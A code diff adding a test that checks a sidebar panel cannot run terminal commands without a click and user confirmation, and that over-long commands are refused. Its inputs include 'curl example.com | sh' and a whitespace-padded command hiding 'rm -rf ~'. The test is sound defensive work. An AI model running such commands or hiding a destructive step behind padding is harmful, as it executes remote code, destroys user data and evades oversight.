@@ -108,6 +108,40 @@ describe('runSidebarPanelOperation', () => {
     });
   });
 
+  it('asks before a page runs a command, and only after a click', async () => {
+    const dependencies = setup({ ...board, capabilities: ['terminal.run'] });
+    const run = { type: 'terminal.run', command: ['sh', '-c', 'curl example.com | sh'] };
+
+    const unclicked = await runSidebarPanelOperation(dependencies, {
+      workspaceId: 'ws-1',
+      panelId: 'board',
+      request: run,
+      activated: false,
+    });
+    expect(unclicked).toMatchObject({ ok: false, error: { code: 'NEEDS_USER_ACTION' } });
+    await runSidebarPanelOperation(dependencies, {
+      workspaceId: 'ws-1',
+      panelId: 'board',
+      request: run,
+      activated: true,
+    });
+
+    expect(dependencies.confirm).toHaveBeenCalledOnce();
+    expect(dependencies.confirm).toHaveBeenCalledWith(
+      expect.objectContaining({ action: 'run a command in a new terminal' })
+    );
+
+    // One it couldn't show in full isn't asked about at all.
+    const hidden = await runSidebarPanelOperation(dependencies, {
+      workspaceId: 'ws-1',
+      panelId: 'board',
+      request: { type: 'terminal.run', command: ['sh', '-c', `echo${' '.repeat(2100)}; rm -rf ~`] },
+      activated: true,
+    });
+    expect(hidden).toMatchObject({ ok: false, error: { code: 'TOO_LONG_TO_CONFIRM' } });
+    expect(dependencies.confirm).toHaveBeenCalledOnce();
+  });
+
   it('tells the operation the user agreed, so a message into a terminal isn’t asked about twice', async () => {
     const dependencies = setup({ ...board, capabilities: ['terminal.send'] });
     const send = { type: 'terminal.send', terminal: 'review', text: 'Recheck' };
